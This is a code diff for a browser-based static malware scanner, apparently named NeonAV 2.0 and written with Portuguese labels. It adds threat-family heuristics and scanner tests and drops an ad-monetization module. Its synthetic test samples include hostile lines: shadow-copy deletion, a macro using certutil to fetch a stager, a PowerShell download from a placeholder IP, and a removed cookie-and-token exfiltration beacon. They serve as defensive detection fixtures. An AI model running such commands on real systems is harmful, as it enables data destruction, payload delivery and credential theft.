+    ".exe", ".scr", ".bat", ".cmd", ".ps1", ".vbs", ".vbe", ".js", ".jse", ".hta", ".msi", ".dll", ".jar", ".apk", ".com", ".pif", ".reg", ".docm", ".xlsm"
 ];
 
 const SUSPICIOUS_TLDS = [".xyz", ".top", ".tk", ".ml", ".ga", ".cf", ".gq", ".work", ".click", ".zip", ".mov"];
@@ -1315,10 +1223,10 @@ function extractIOCs(text) {
 
 function classifyRisk(score) {
     const n = Number(score);
-    if (!Number.isFinite(n) || n < 25) return { level: "low", label: "BAIXO" };
-    if (n < 50) return { level: "medium", label: "MÉDIO" };
-    if (n < 75) return { level: "high", label: "ALTO" };
-    return { level: "critical", label: "CRÍTICO" };
+    if (!Number.isFinite(n) || n < 25) return { level: "low", label: "LIMPO / BAIXO" };
+    if (n < 50) return { level: "medium", label: "SUSPEITO / MÉDIO" };
+    if (n < 75) return { level: "high", label: "AMEAÇA / ALTO" };
+    return { level: "critical", label: "VÍRUS / CRÍTICO" };
 }
 
 function filterReports(list, { query = "", risk = "all" } = {}) {
@@ -1328,8 +1236,9 @@ function filterReports(list, { query = "", risk = "all" } = {}) {
         if (!q) return true;
         const nameMatch = String(item.name || "").toLowerCase().includes(q);
         const hashMatch = String(item.hash || "").toLowerCase().includes(q);
+        const familyMatch = String(item.detectedFamily || "").toLowerCase().includes(q);
         const iocMatch = Array.isArray(item.iocs) && item.iocs.some(i => String(i).toLowerCase().includes(q));
-        return nameMatch || hashMatch || iocMatch;
+        return nameMatch || hashMatch || familyMatch || iocMatch;
     });
 }
 
@@ -1350,13 +1259,14 @@ function buildJSONExport(data) {
 
 function buildCSVExport(data) {
     const list = Array.isArray(data) ? data : [];
-    const header = ["Nome", "Origem", "Risco", "Score", "Tamanho_Bytes", "Entropia", "SHA512", "Data"];
+    const header = ["Nome", "Origem", "Classificacao", "Familia_Ameaca", "Score", "Tamanho_Bytes", "Entropia", "SHA512", "Data"];
     const escapeCell = v => `"${String(v ?? "").replace(/"/g, '""')}"`;
 
     const rows = list.map(r => [
         escapeCell(r.name),
         escapeCell(r.kind),
         escapeCell(r.riskLabel),
+        escapeCell(r.detectedFamily || "Nenhuma"),
         escapeCell(r.score),
         escapeCell(r.size),
         escapeCell(r.entropy),
@@ -1375,6 +1285,7 @@ async function analyzeFileBuffer({ name, size, buffer, isSynthetic = false }, co
 
     let score = 0;
     const reasons = [];
+    const families = new Set();
     let iocs = [];
 
     const lowerName = name.toLowerCase();
@@ -1383,38 +1294,74 @@ async function analyzeFileBuffer({ name, size, buffer, isSynthetic = false }, co
     if (config.extension) {
         if (SUSPICIOUS_EXTENSIONS.includes(ext)) {
             score += 18;
-            reasons.push(`Extensão executável ou de script detectada (${ext}).`);
+            reasons.push(`Extensão executável ou de script de alto risco (${ext}).`);
         }
-        if (/\.(pdf|doc|docx|jpg|png|txt)\.(exe|scr|bat|vbs|js|ps1)$/i.test(lowerName)) {
-            score += 30;
-            reasons.push("Técnica de dupla extensão detectada (mascaramento de arquivo).");
+        if (/\.(pdf|doc|docx|jpg|png|txt|mp4)\.(exe|scr|bat|vbs|js|ps1|cmd)$/i.test(lowerName)) {
+            score += 35;
+            families.add("Trojan.Masquerade");
+            reasons.push("Técnica de dupla extensão detectada (disfarce de documento/mídia para enganar a vítima).");
         }
         if (magic.includes("MZ/PE") && ![".exe", ".dll", ".scr", ".sys"].includes(ext)) {
-            score += 28;
-            reasons.push(`Divergência de cabeçalho: assinatura binária MZ/PE em arquivo "${ext || "sem extensão"}".`);
+            score += 32;
+            families.add("Trojan.SpoofedPE");
+            reasons.push(`Cabeçalho executável Windows (MZ/PE) oculto em arquivo "${ext || "sem extensão"}".`);
         }
     }
 
     if (config.entropy && bytes.length > 64) {
         if (entropy >= 7.5) {
             score += 22;
-            reasons.push(`Entropia muito elevada (${entropy} bits/byte) — possível empacotamento ou criptografia.`);
+            reasons.push(`Entropia muito elevada (${entropy} bits/byte) — forte indício de packer (UPX/Themida) ou payload criptografado.`);
         } else if (entropy >= 6.8) {
             score += 10;
             reasons.push(`Entropia moderada-alta (${entropy} bits/byte).`);
         }
     }
 
-    const sampleBytes = bytes.slice(0, 512 * 1024);
+    const sampleBytes = bytes.slice(0, 768 * 1024);
     const textContent = new TextDecoder("utf-8", { fatal: false }).decode(sampleBytes);
     const lowerText = textContent.toLowerCase();
 
     if (config.ioc) {
-        for (const rule of HEURISTIC_RULES) {
+        for (const rule of VIRUS_SIGNATURES) {
             const matched = rule.patterns.filter(p => lowerText.includes(p));
             if (matched.length > 0) {
                 score += rule.score;
-                reasons.push(`${rule.name} (padrões: ${matched.slice(0, 3).join(", ")}).`);
+                families.add(rule.family);
+                reasons.push(`[${rule.family}] ${rule.name} (assinaturas: ${matched.slice(0, 3).join(", ")}).`);
+            }
+        }
+
+        if ([".js", ".vbs", ".ps1", ".bat", ".cmd", ".html", ".hta"].includes(ext)) {
+            const longBase64 = textContent.match(/[A-Za-z0-9+/]{140,}={0,2}/);
+            if (longBase64) {
+                score += 16;
+                families.add("Obfuscator.Base64");
+                reasons.push("Bloco Base64 extenso embutido em script (comum em droppers sem arquivo).");
+            }
+        }
+    }
+
+    if (config.binary !== false) {
+        if (magic.includes("MZ/PE") || [".exe", ".dll", ".scr"].includes(ext)) {
+            const foundApis = PE_SUSPICIOUS_APIS.filter(api => lowerText.includes(api));
+            if (foundApis.length >= 2) {
+                score += Math.min(36, foundApis.length * 10);
+                families.add("Trojan.ProcessInjector");
+                reasons.push(`APIs nativas Windows de injeção/hooking detectadas no binário: ${foundApis.slice(0, 4).join(", ")}.`);
+            }
+            if (lowerText.includes("upx0") || lowerText.includes("upx1")) {
+                score += 14;
+                reasons.push("Assinatura de compressor executável UPX detectada.");
+            }
+        }
+
+        if (ext === ".apk" || (magic.includes("ZIP") && lowerText.includes("androidmanifest.xml"))) {
+            const foundPerms = APK_DANGEROUS_PERMISSIONS.filter(p => lowerText.includes(p));
+            if (foundPerms.length >= 2) {
+                score += Math.min(40, foundPerms.length * 14);
+                families.add("Android.TrojanSpy");
+                reasons.push(`Permissões críticas de Trojan Android identificadas: ${foundPerms.map(p => p.split(".").pop()).join(", ")}.`);
             }
         }
     }
@@ -1423,16 +1370,18 @@ async function analyzeFileBuffer({ name, size, buffer, isSynthetic = false }, co
         iocs = extractIOCs(textContent);
         if (iocs.length > 0) {
             score += Math.min(15, iocs.length * 3);
-            reasons.push(`${iocs.length} indicador(es) de rede (URL/IP) embutido(s).`);
+            reasons.push(`${iocs.length} indicador(es) de rede / possível servidor C2 extraído(s).`);
         }
     }
 
     score = Math.min(100, score);
     if (reasons.length === 0) {
-        reasons.push("Nenhum indicador heurístico ou assinatura suspeita encontrada.");
+        reasons.push("Nenhuma assinatura de vírus, macro maliciosa ou anomalia estrutural detectada.");
     }
 
     const risk = classifyRisk(score);
+    const detectedFamily = families.size > 0 ? Array.from(families)[0] : "";
+
     return {
         id: uuid(),
         kind: isSynthetic ? "AMOSTRA SINTÉTICA" : "ARQUIVO REAL",
@@ -1444,6 +1393,7 @@ async function analyzeFileBuffer({ name, size, buffer, isSynthetic = false }, co
         score,
         riskLevel: risk.level,
         riskLabel: risk.label,
+        detectedFamily,
         reasons,
         iocs,
         timestamp: Date.now()
@@ -1457,7 +1407,9 @@ async function analyzeURLStatic(parsedUrl) {
 
     let score = 0;
     const reasons = [];
+    let detectedFamily = "";
     const host = parsedUrl.hostname.toLowerCase();
+    const pathLower = parsedUrl.pathname.toLowerCase();
 
     if (parsedUrl.protocol === "http:") {
         score += 18;
@@ -1466,22 +1418,31 @@ async function analyzeURLStatic(parsedUrl) {
 
     if (/^(?:\d{1,3}\.){3}\d{1,3}$/.test(host)) {
         score += 32;
-        reasons.push("Host utiliza endereço IP direto em vez de domínio registrado.");
+        detectedFamily = "C2.DirectIP";
+        reasons.push("Host utiliza endereço IP direto (padrão frequente em servidores C2 de malwares).");
+    }
+
+    if (SUSPICIOUS_EXTENSIONS.some(ext => pathLower.endsWith(ext))) {
+        score += 30;
+        detectedFamily = detectedFamily || "Malware.DirectDownload";
+        reasons.push("URL aponta diretamente para download de executável, script ou APK.");
     }
 
     if (host.includes("xn--")) {
         score += 28;
+        detectedFamily = detectedFamily || "Phishing.Homograph";
         reasons.push("Domínio internacionalizado em Punycode (risco de ataque homográfico).");
     }
 
     if (parsedUrl.username || fullStr.includes("@")) {
         score += 30;
-        reasons.push("Presença de '@' na URL (técnica clássica de ofuscação de destino).");
+        detectedFamily = detectedFamily || "Phishing.Redirect";
+        reasons.push("Presença de '@' na URL (técnica de ofuscação de destino).");
     }
 
     if (SUSPICIOUS_TLDS.some(tld => host.endsWith(tld))) {
         score += 20;
-        reasons.push("TLD frequentemente associado a campanhas descartáveis de phishing.");
+        reasons.push("TLD frequentemente associado a campanhas descartáveis de phishing/malware.");
     }
 
     const subdomains = host.split(".").length - 2;
@@ -1494,6 +1455,7 @@ async function analyzeURLStatic(parsedUrl) {
     const foundKw = phishingKeywords.filter(k => fullStr.toLowerCase().includes(k));
     if (foundKw.length >= 2) {
         score += 20;
+        detectedFamily = detectedFamily || "Phishing.Lure";
         reasons.push(`Múltiplos termos sensíveis na estrutura da URL (${foundKw.join(", ")}).`);
     }
 
@@ -1514,6 +1476,7 @@ async function analyzeURLStatic(parsedUrl) {
         score,
         riskLevel: risk.level,
         riskLabel: risk.label,
+        detectedFamily,
         reasons,
         iocs: [host],
         timestamp: Date.now()
@@ -1565,6 +1528,7 @@ function getEngineConfig() {
         entropy: $("cfgEntropy").checked,
         extension: $("cfgExtension").checked,
         ioc: $("cfgIoc").checked,
+        binary: $("cfgBinary").checked,
         sizeLimitMB: Number($("sizeLimit").value) || 10
     };
 }
@@ -1627,6 +1591,7 @@ function renderResults() {
                     <div class="filename">
                         ${escapeHTML(item.name)}
                         <span class="source-tag">${escapeHTML(item.kind)}</span>
+                        ${item.detectedFamily ? `<span class="virus-family-tag">🦠 ${escapeHTML(item.detectedFamily)}</span>` : ""}
                     </div>
                     <div class="meta">${escapeHTML(formatDate(item.timestamp))} • ${escapeHTML(item.magic)}</div>
                 </div>
@@ -1644,7 +1609,7 @@ function renderResults() {
             </div>
 
             <div class="reasons">
-                <strong style="font-size:12px; color:var(--muted);">Diagnóstico Técnico:</strong>
+                <strong style="font-size:12px; color:var(--muted);">Diagnóstico Forense:</strong>
                 <ul>
                     ${item.reasons.map(r => `<li>${escapeHTML(r)}</li>`).join("")}
                 </ul>
@@ -1675,7 +1640,7 @@ function enqueueFiles(fileList, isSynthetic = false) {
 
     updateQueueUI();
     if (accepted > 0) {
-        $("progressText").textContent = `${fileQueue.length} item(ns) pronto(s) na fila para análise.`;
+        $("progressText").textContent = `${fileQueue.length} item(ns) pronto(s) na fila para varredura.`;
         addLog(`${accepted} arquivo(s) validado(s) e enfileirado(s).`);
     }
 }
@@ -1689,7 +1654,7 @@ async function processQueue() {
 
     isScanning = true;
     $("scanBtn").disabled = true;
-    $("status").textContent = "● ANALISANDO...";
+    $("status").textContent = "● VARRENDO AMEAÇAS...";
     const cfg = getEngineConfig();
     const total = fileQueue.length;
 
@@ -1697,7 +1662,7 @@ async function processQueue() {
         const item = fileQueue[i];
         const pct = Math.round(((i + 1) / total) * 100);
         $("progressBar").style.width = `${pct}%`;
-        $("progressText").textContent = `Analisando (${i + 1}/${total}): ${item.file.name}`;
+        $("progressText").textContent = `Inspecionando (${i + 1}/${total}): ${item.file.name}`;
 
         try {
             const buffer = await item.file.arrayBuffer();
@@ -1709,7 +1674,8 @@ async function processQueue() {
             }, cfg);
 
             resultsData.unshift(report);
-            addLog(`Concluído: ${report.name} [Score ${report.score} - ${report.riskLabel}]`);
+            const famText = report.detectedFamily ? ` [${report.detectedFamily}]` : "";
+            addLog(`Concluído: ${report.name}${famText} -> Score ${report.score} (${report.riskLabel})`, report.score >= 50 ? "err" : "info");
         } catch (err) {
             addLog(`Erro ao ler "${item.file.name}": ${err.message}`, "err");
         }
@@ -1721,14 +1687,10 @@ async function processQueue() {
     updateMetricsUI();
     renderResults();
 
-    $("progressText").textContent = `Análise concluída (${total} item(ns) processado(s)).`;
-    $("status").textContent = "● SISTEMA PRONTO";
+    $("progressText").textContent = `Varredura concluída (${total} item(ns) processado(s)).`;
+    $("status").textContent = "● MOTOR ANTI-MALWARE ATIVO";
     $("scanBtn").disabled = false;
     isScanning = false;
-
-    if (monetizationConfig.postScanInterstitial && total > 0) {
-        requestInterstitialAd("conclusao_da_fila", false);
-    }
 }
 
 /* =========================================================
@@ -1760,39 +1722,57 @@ $("csvBtn").addEventListener("click", () => {
 
 $("htmlBtn").addEventListener("click", () => {
     if (!resultsData.length) return addLog("Sem dados para exportar.", "warn");
-    const html = `<!DOCTYPE html><html lang="pt-BR"><head><meta charset="UTF-8"><title>Laudo NeonAV 2.0</title>
+    const html = `<!DOCTYPE html><html lang="pt-BR"><head><meta charset="UTF-8"><title>Laudo Anti-Malware NeonAV 2.0</title>
     <style>body{font-family:Arial,sans-serif;background:#07130d;color:#eafff2;padding:24px}table{width:100%;border-collapse:collapse}th,td{border:1px solid #123b27;padding:10px;text-align:left;font-size:13px}th{background:#0b1c13;color:#00ff88}</style>
-    </head><body><h1>Relatório de Inspeção Estática — NeonAV 2.0</h1><p>Gerado em: ${escapeHTML(formatDate(Date.now()))}</p>
-    <table><thead><tr><th>Item</th><th>Tipo</th><th>Risco</th><th>Score</th><th>Entropia</th><th>SHA-512</th></tr></thead><tbody>
-    ${resultsData.map(r => `<tr><td>${escapeHTML(r.name)}</td><td>${escapeHTML(r.kind)}</td><td>${escapeHTML(r.riskLabel)}</td><td>${r.score}/100</td><td>${r.entropy}</td><td style="font-family:monospace;font-size:11px">${escapeHTML(r.hash)}</td></tr>`).join("")}
+    </head><body><h1>Relatório Forense Anti-Malware — NeonAV 2.0</h1><p>Gerado em: ${escapeHTML(formatDate(Date.now()))}</p>
+    <table><thead><tr><th>Item</th><th>Família</th><th>Risco</th><th>Score</th><th>Entropia</th><th>SHA-512</th></tr></thead><tbody>
+    ${resultsData.map(r => `<tr><td>${escapeHTML(r.name)}</td><td>${escapeHTML(r.detectedFamily || "Limpo")}</td><td>${escapeHTML(r.riskLabel)}</td><td>${r.score}/100</td><td>${r.entropy}</td><td style="font-family:monospace;font-size:11px">${escapeHTML(r.hash)}</td></tr>`).join("")}
     </tbody></table></body></html>`;
     downloadBlob(html, `neonav-relatorio-${Date.now()}.html`, "text/html;charset=utf-8");
     addLog("Relatório HTML exportado.");
 });
 
 /* =========================================================
-   6. AMOSTRAS SINTÉTICAS (INOFENSIVAS)
+   6. AMOSTRAS SINTÉTICAS DE VÍRUS (INOFENSIVAS)
 ========================================================= */
 const SYNTHETIC_SAMPLES = {
     clean: {
         name: "[AMOSTRA]_relatorio_mensal.txt",
         content: "Relatório operacional interno.\nStatus: Normal.\nNenhuma rotina executável presente."
     },
-    js: {
-        name: "[AMOSTRA]_script_ofuscado.js",
-        content: "// Amostra sintética educativa\nconst payload = atob('YWxlcnQoMSk=');\ndocument.addEventListener('keydown', (e) => eval(payload));"
+    ransomware: {
+        name: "[AMOSTRA]_ransomware_locker.bat",
+        content: "@echo off\nREM Amostra sintetica educativa\nvssadmin delete shadows /all /quiet\nbcdedit /set {default} recoveryenabled no\necho YOUR FILES ARE ENCRYPTED - Contact http://198.51.100.88/decrypt"
     },
-    stealer: {
-        name: "[AMOSTRA]_coletor_sessao.js",
-        content: "// Amostra sintética educativa\nconst data = document.cookie + localStorage.getItem('token');\nnavigator.sendBeacon('http://198.51.100.42/collect', data);"
+    trojan_pe: {
+        name: "[AMOSTRA]_injetor_processo.exe",
+        buildBuffer() {
+            const header = new Uint8Array([0x4D, 0x5A, 0x90, 0x00]);
+            const body = new TextEncoder().encode("\nKERNEL32.dll VirtualAllocEx WriteProcessMemory CreateRemoteThread http://203.0.113.55/gate.php");
+            const combined = new Uint8Array(header.length + body.length);
+            combined.set(header, 0);
+            combined.set(body, header.length);
+            return combined.buffer;
+        }
+    },
+    trojan_apk: {
+        name: "[AMOSTRA]_trojan_bancario.apk",
+        buildBuffer() {
+            const header = new Uint8Array([0x50, 0x4B, 0x03, 0x04]);
+            const body = new TextEncoder().encode("\nAndroidManifest.xml android.permission.BIND_ACCESSIBILITY_SERVICE android.permission.READ_SMS android.permission.SYSTEM_ALERT_WINDOW http://198.51.100.77/panel");
+            const combined = new Uint8Array(header.length + body.length);
+            combined.set(header, 0);
+            combined.set(body, header.length);
+            return combined.buffer;
+        }
     },
     powershell: {
         name: "[AMOSTRA]_dropper.ps1",
-        content: "# Amostra sintética educativa\npowershell.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA=\nInvoke-Expression $cmd"
+        content: "# Amostra sintética educativa\npowershell.exe -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA=\nInvoke-WebRequest http://203.0.113.42/payload.bin"
     },
-    phishing: {
-        name: "[AMOSTRA]_login_falso.html",
-        content: `<!-- Amostra sintética educativa -->\n<form action="http://203.0.113.99/auth" method="POST">\n<input type="password" name="senha">\n</form>`
+    macro: {
+        name: "[AMOSTRA]_fatura_urgente.docm",
+        content: "' Amostra sintética educativa\nSub AutoOpen()\n  Dim sh As Object\n  Set sh = CreateObject(\"WScript.Shell\")\n  sh.Run \"cmd.exe /c certutil -urlcache -f http://198.51.100.12/stager.exe\"\nEnd Sub"
     }
 };
 
@@ -1801,264 +1781,15 @@ document.querySelectorAll("[data-test]").forEach(btn => {
         const key = btn.getAttribute("data-test");
         const sample = SYNTHETIC_SAMPLES[key];
         if (!sample) return;
-        const file = new File([sample.content], sample.name, { type: "text/plain" });
+        const payload = typeof sample.buildBuffer === "function" ? sample.buildBuffer() : sample.content;
+        const file = new File([payload], sample.name, { type: "application/octet-stream" });
         enqueueFiles([file], true);
         $("testModal").classList.remove("show");
     });
 });
 
 /* =========================================================
-   7. MONETIZAÇÃO (ADMOB VALIDATOR, COOLDOWN & ANDROID BRIDGE)
-========================================================= */
-const MONETIZATION_STORAGE_KEY = "neonav-pro-ultra-v2-monetization";
-const INTERSTITIAL_COOLDOWN_MS = 90 * 1000;
-
-let monetizationConfig = {
-    appId: "",
-    bannerUnitId: "",
-    interstitialUnitId: "",
-    rewardedUnitId: "",
-    nativeUnitId: "",
-    stickyBannerEnabled: true,
-    postScanInterstitial: false,
-    lastInterstitialAt: 0,
-    impressions: 0,
-    rewardsEarned: 0
-};
-
-function validateAdMobIds({ appId = "", bannerUnitId = "", interstitialUnitId = "", rewardedUnitId = "", nativeUnitId = "" } = {}) {
-    const appRegex = /^ca-app-pub-\d{16}~\d{10}$/;
-    const unitRegex = /^ca-app-pub-\d{16}\/\d{10}$/;
-
-    const cleanApp = String(appId).trim();
-    const units = [
-        { label: "Banner", value: String(bannerUnitId).trim() },
-        { label: "Interstitial", value: String(interstitialUnitId).trim() },
-        { label: "Rewarded", value: String(rewardedUnitId).trim() },
-        { label: "Native Advanced", value: String(nativeUnitId).trim() }
-    ];
-
-    if (cleanApp && !appRegex.test(cleanApp)) {
-        return { valid: false, error: "App ID inválido. Formato esperado: ca-app-pub-16dígitos~10dígitos." };
-    }
-
-    for (const u of units) {
-        if (u.value && !unitRegex.test(u.value)) {
-            return { valid: false, error: `${u.label} Unit ID inválido. Formato esperado: ca-app-pub-16dígitos/10dígitos.` };
-        }
-    }
-
-    const configuredCount = units.filter(u => u.value.length > 0).length;
-    return {
-        valid: true,
-        productionReady: Boolean(cleanApp) && configuredCount > 0,
-        configuredCount
-    };
-}
-
-function canTriggerInterstitial(nowMs = Date.now(), lastAtMs = monetizationConfig.lastInterstitialAt, forceManual = false) {
-    if (forceManual) return true;
-    return (nowMs - Number(lastAtMs || 0)) >= INTERSTITIAL_COOLDOWN_MS;
-}
-
-function hasAndroidAdBridge() {
-    return Boolean(
-        window.NeonAVBridge &&
-        typeof window.NeonAVBridge.showInterstitial === "function" &&
-        typeof window.NeonAVBridge.showRewarded === "function"
-    );
-}
-
-function loadMonetizationConfig() {
-    try {
-        const raw = localStorage.getItem(MONETIZATION_STORAGE_KEY);
-        if (!raw) return;
-        const parsed = JSON.parse(raw);
-        if (parsed && typeof parsed === "object") {
-            monetizationConfig = {
-                appId: String(parsed.appId || "").slice(0, 64),
-                bannerUnitId: String(parsed.bannerUnitId || "").slice(0, 64),
-                interstitialUnitId: String(parsed.interstitialUnitId || "").slice(0, 64),
-                rewardedUnitId: String(parsed.rewardedUnitId || "").slice(0, 64),
-                nativeUnitId: String(parsed.nativeUnitId || "").slice(0, 64),
-                stickyBannerEnabled: parsed.stickyBannerEnabled !== false,
-                postScanInterstitial: Boolean(parsed.postScanInterstitial),
-                lastInterstitialAt: Number(parsed.lastInterstitialAt) || 0,
-                impressions: Number(parsed.impressions) || 0,
-                rewardsEarned: Number(parsed.rewardsEarned) || 0
-            };
-        }
-    } catch {
-        localStorage.removeItem(MONETIZATION_STORAGE_KEY);
-    }
-}
-
-function saveMonetizationConfig() {
-    try {
-        localStorage.setItem(MONETIZATION_STORAGE_KEY, JSON.stringify(monetizationConfig));
-    } catch {
-        addLog("Aviso: não foi possível salvar configuração de monetização.", "warn");
-    }
-}
-
-function renderMonetizationUI() {
-    const isNative = hasAndroidAdBridge();
-    const validation = validateAdMobIds(monetizationConfig);
-
-    $("monetizationModeLabel").textContent = isNative
-        ? "Ambiente: Android WebView Nativo (NeonAVBridge conectado)"
-        : "Ambiente: Navegador Web (Simulação Segura de Slots)";
-
-    const badge = $("adRuntimeBadge");
-    badge.textContent = isNative ? "ANDROID ADMOB" : validation.productionReady ? "IDs CONFIGURADOS" : "WEB FALLBACK";
-    badge.classList.toggle("ready", isNative || validation.productionReady);
-
-    $("cfgStickyBanner").checked = monetizationConfig.stickyBannerEnabled;
-    $("cfgPostScanAd").checked = monetizationConfig.postScanInterstitial;
-    $("admobAppIdInput").value = monetizationConfig.appId;
-    $("admobBannerIdInput").value = monetizationConfig.bannerUnitId;
-    $("admobInterstitialIdInput").value = monetizationConfig.interstitialUnitId;
-    $("admobRewardedIdInput").value = monetizationConfig.rewardedUnitId;
-    $("admobNativeIdInput").value = monetizationConfig.nativeUnitId;
-
-    const unitLabel = monetizationConfig.nativeUnitId || monetizationConfig.bannerUnitId
-        ? `Unit Ativa: ${monetizationConfig.nativeUnitId || monetizationConfig.bannerUnitId} • Impressões: ${monetizationConfig.impressions}`
-        : `Modo demonstração local • Impressões: ${monetizationConfig.impressions} • Recompensas: ${monetizationConfig.rewardsEarned}`;
-    $("bannerAdUnitText").textContent = unitLabel;
-
-    $("adValidationStatus").textContent = validation.productionReady
-        ? `Status: Pronto para ponte AdMob (${validation.configuredCount} unidade(s) validada(s)).`
-        : "Status: Modo Demo Local (preencha App ID + Unit IDs para produção).";
-
-    const stickyBar = $("stickyBannerBar");
-    stickyBar.classList.toggle("hidden", !monetizationConfig.stickyBannerEnabled);
-    document.body.style.paddingBottom = monetizationConfig.stickyBannerEnabled ? "76px" : "20px";
-    $("stickyBannerText").textContent = monetizationConfig.bannerUnitId
-        ? `NeonAV Pro • Banner AdMob (${monetizationConfig.bannerUnitId})`
-        : "NeonAV Secure PRO ULTRA 2.0 • Slot Banner Adaptativo (320x50)";
-}
-
-function refreshBannerSlot() {
-    monetizationConfig.impressions++;
-    if (hasAndroidAdBridge()) {
-        if (typeof window.NeonAVBridge.refreshBanner === "function") {
-            window.NeonAVBridge.refreshBanner(monetizationConfig.bannerUnitId);
-        }
-        if (typeof window.NeonAVBridge.renderNativeAd === "function" && monetizationConfig.nativeUnitId) {
-            window.NeonAVBridge.renderNativeAd(monetizationConfig.nativeUnitId);
-        }
-    }
-    saveMonetizationConfig();
-    renderMonetizationUI();
-    addLog(`Slots Banner/Native atualizados (${monetizationConfig.impressions} impressões).`);
-}
-
-function requestInterstitialAd(reason = "manual", forceManual = true) {
-    const now = Date.now();
-    if (!canTriggerInterstitial(now, monetizationConfig.lastInterstitialAt, forceManual)) {
-        addLog(`Interstitial ignorado pelo cooldown de 90s (${reason}).`);
-        return false;
-    }
-
-    monetizationConfig.lastInterstitialAt = now;
-    monetizationConfig.impressions++;
-    saveMonetizationConfig();
-    renderMonetizationUI();
-
-    if (hasAndroidAdBridge()) {
-        window.NeonAVBridge.showInterstitial(monetizationConfig.interstitialUnitId, reason);
-        addLog(`Interstitial nativo solicitado (${reason}).`);
-        return true;
-    }
-
-    addLog(`[DEMO WEB] Interstitial exibido (${reason}).`);
-    return true;
-}
-
-function requestRewardedAd(onRewardGranted) {
-    if (hasAndroidAdBridge()) {
-        window.NeonAVBridge.showRewarded(monetizationConfig.rewardedUnitId, "export_bonus");
-        addLog("Rewarded nativo solicitado ao Android WebView.");
-        return;
-    }
-    monetizationConfig.rewardsEarned++;
-    saveMonetizationConfig();
-    renderMonetizationUI();
-    addLog("[DEMO WEB] Recompensa concedida: exportação prioritária habilitada.");
-    if (typeof onRewardGranted === "function") onRewardGranted();
-}
-
-window.onNativeRewardEarned = function (rewardType = "bonus") {
-    monetizationConfig.rewardsEarned++;
-    saveMonetizationConfig();
-    renderMonetizationUI();
-    addLog(`Recompensa nativa confirmada (${rewardType}). Total: ${monetizationConfig.rewardsEarned}.`);
-};
-
-$("refreshBannerBtn").addEventListener("click", refreshBannerSlot);
-$("triggerInterstitialBtn").addEventListener("click", () => requestInterstitialAd("teste_manual", true));
-$("triggerRewardedBtn").addEventListener("click", () => requestRewardedAd());
-
-$("cfgStickyBanner").addEventListener("change", e => {
-    monetizationConfig.stickyBannerEnabled = Boolean(e.target.checked);
-    saveMonetizationConfig();
-    renderMonetizationUI();
-});
-
-$("closeStickyBannerBtn").addEventListener("click", () => {
-    monetizationConfig.stickyBannerEnabled = false;
-    saveMonetizationConfig();
-    renderMonetizationUI();
-});
-
-$("cfgPostScanAd").addEventListener("change", e => {
-    monetizationConfig.postScanInterstitial = Boolean(e.target.checked);
-    saveMonetizationConfig();
-    addLog(`Interstitial automático após fila ${monetizationConfig.postScanInterstitial ? "ativado" : "desativado"}.`);
-});
-
-$("saveMonetizationBtn").addEventListener("click", () => {
-    const candidate = {
-        appId: $("admobAppIdInput").value.trim(),
-        bannerUnitId: $("admobBannerIdInput").value.trim(),
-        interstitialUnitId: $("admobInterstitialIdInput").value.trim(),
-        rewardedUnitId: $("admobRewardedIdInput").value.trim(),
-        nativeUnitId: $("admobNativeIdInput").value.trim()
-    };
-
-    const check = validateAdMobIds(candidate);
-    if (!check.valid) {
-        $("adValidationStatus").textContent = `Erro: ${check.error}`;
-        addLog(`Falha ao salvar AdMob IDs: ${check.error}`, "err");
-        return;
-    }
-
-    Object.assign(monetizationConfig, candidate);
-    saveMonetizationConfig();
-    renderMonetizationUI();
-    addLog(`Configurações AdMob validadas e salvas (${check.configuredCount} unidade(s)).`);
-});
-
-$("resetMonetizationBtn").addEventListener("click", () => {
-    monetizationConfig = {
-        appId: "",
-        bannerUnitId: "",
-        interstitialUnitId: "",
-        rewardedUnitId: "",
-        nativeUnitId: "",
-        stickyBannerEnabled: true,
-        postScanInterstitial: false,
-        lastInterstitialAt: 0,
-        impressions: 0,
-        rewardsEarned: 0
-    };
-    localStorage.removeItem(MONETIZATION_STORAGE_KEY);
-    renderMonetizationUI();
-    addLog("Dados e IDs de monetização resetados.");
-});
-
-/* =========================================================
-   8. SIMULADOR DE FIREWALL / IPS (SEPARADO DO SCANNER REAL)
+   7. SIMULADOR DE FIREWALL / IPS (SEPARADO DO SCANNER REAL)
 ========================================================= */
 const SIM_ATTACK_TEMPLATES = {
     ddos: { label: "DDoS SYN/HTTP Flood", details: "Rajada sintética de 38.000 req/s na porta 443" },
@@ -2126,7 +1857,7 @@ function renderFirewallSim() {
 }
 
 /* =========================================================
-   9. SUÍTE DE TESTES AUTOMATIZADOS (12 ASSERÇÕES)
+   8. SUÍTE DE TESTES AUTOMATIZADOS (14 ASSERÇÕES)
 ========================================================= */
 async function runAutomatedTestSuite() {
     const t0 = performance.now();
@@ -2173,10 +1904,10 @@ async function runAutomatedTestSuite() {
         if (digest.length !== 128) throw new Error(`Tamanho de SHA-512 inválido: ${digest.length}`);
     });
 
-    await assertCase("6. Detecção Heurística em Amostra Sintética Suspeita", async () => {
-        const buf = new TextEncoder().encode("powershell.exe -EncodedCommand AAA; eval(atob('x'))").buffer;
+    await assertCase("6. Detecção Heurística em Script Malicioso (.ps1)", async () => {
+        const buf = new TextEncoder().encode("powershell.exe -EncodedCommand AAA; Invoke-Expression $x").buffer;
         const res = await analyzeFileBuffer({ name: "teste.ps1", size: buf.byteLength, buffer: buf, isSynthetic: true }, {
-            urls: true, entropy: true, extension: true, ioc: true
+            urls: true, entropy: true, extension: true, ioc: true, binary: true
         });
         if (res.score < 50) throw new Error(`Score esperado >= 50, obtido ${res.score}`);
     });
@@ -2184,7 +1915,7 @@ async function runAutomatedTestSuite() {
     await assertCase("7. Classificação Limpa em Arquivo Inofensivo", async () => {
         const buf = new TextEncoder().encode("Apenas texto simples de documentação.").buffer;
         const res = await analyzeFileBuffer({ name: "notas.txt", size: buf.byteLength, buffer: buf, isSynthetic: true }, {
-            urls: true, entropy: true, extension: true, ioc: true
+            urls: true, entropy: true, extension: true, ioc: true, binary: true
         });
         if (res.riskLevel !== "low") throw new Error(`Esperado risco 'low', obtido '${res.riskLevel}'`);
     });
@@ -2220,18 +1951,18 @@ async function runAutomatedTestSuite() {
         }
     });
 
-    await assertCase("10. Filtros de Risco e Busca por IOC/Hash (filterReports)", () => {
+    await assertCase("10. Filtros de Risco e Busca por Família/IOC (filterReports)", () => {
         const sample = [
-            { name: "dropper.ps1", hash: "abc123", riskLevel: "critical", iocs: ["203.0.113.10"] },
